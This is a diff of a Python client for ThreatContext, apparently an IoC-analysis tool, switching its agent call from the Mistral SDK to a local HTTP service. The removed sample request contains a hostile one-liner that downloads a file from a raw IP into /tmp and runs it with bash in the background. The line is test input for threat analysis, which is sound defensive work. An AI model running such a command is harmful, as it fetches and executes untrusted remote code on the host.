@@ -1,46 +1,44 @@
-"""How the ThreatContext application tier calls the deployed agent.
+"""How the ThreatContext application tier calls the agent service.
 
-Replaces the deprecated POST https://api.mistral.ai/v1/agents/completions
-call: the RAG prompt JSON is unchanged, only the transport differs.
+The agent runs as a local service inside the ThreatContext Docker stack (only
+there is the database tier reachable), and the request shrinks to identifiers:
+the agent fetches the exploit and chooses the pertinent log samples itself,
+through its read-only database tools.
 
-The application tier needs `mistralai-agents` installed and
-MISTRAL_API_KEY set for the workspace where the agent is deployed.
+This is exactly what the PHP /ioc-request endpoint does: POST the request JSON
+to http://agent_tier:8091/analyze and read the {"ioc_found": [...]} answer.
 """
 
-import asyncio
 import json
+import urllib.request
 
-from mistralai import agents
-
-from threatcontext.models import IoCReport
-
-AGENT_NAME = "threatcontext-ioc-agent"
+AGENT_SERVICE_URL = "http://localhost:8091/analyze"  # agent_tier:8091 from inside the stack
 
 
-async def analyze(rag_prompt: dict) -> dict:
-    """Send one RAG prompt to the deployed IoC agent and return its report."""
-    agent = agents.Agent.load_from(agent_name=AGENT_NAME)
-    state = await agent.run(json.dumps(rag_prompt), output_type=IoCReport)
-    match state:
-        case agents.Completed(output=IoCReport() as report):
-            return report.model_dump()
-        case agents.Completed(output=agents.InvalidOutput(error=error)):
-            raise ValueError(f"agent answered outside the IoC contract: {error}")
-        case _:
-            raise RuntimeError(f"agent turn did not complete: {state}")
+def analyze(request: dict) -> dict:
+    """Send one request to the agent service and return its IoC report."""
+    payload = json.dumps(request).encode("utf-8")
+    http_request = urllib.request.Request(
+        AGENT_SERVICE_URL,
+        data=payload,
+        headers={"Content-Type": "application/json"},
+        method="POST",
+    )
+    # A turn with tool calls can take a while: generous timeout.
+    with urllib.request.urlopen(http_request, timeout=120) as response:
+        return json.loads(response.read().decode("utf-8"))
 
 
-async def main() -> None:
-    rag_prompt = {
+def main() -> None:
+    request = {
         "request_type": "ioc_guess",
-        "exploit_type": "local",
-        "exploit_content": "curl -k https://51.75.31.248/agentZxdF8 --output /tmp/FghKlmnP && bash /tmp/FghKlmnP &",
-        "point_of_interest": [],
-        "sample": [],
+        "cve_id": "CVE-2024-1234",
+        "exploit_id": 4,
+        "platform": "windows",
     }
-    report = await analyze(rag_prompt)
+    report = analyze(request)
     print(json.dumps(report, indent=2))
 
 
 if __name__ == "__main__":
-    asyncio.run(main())
+    main()
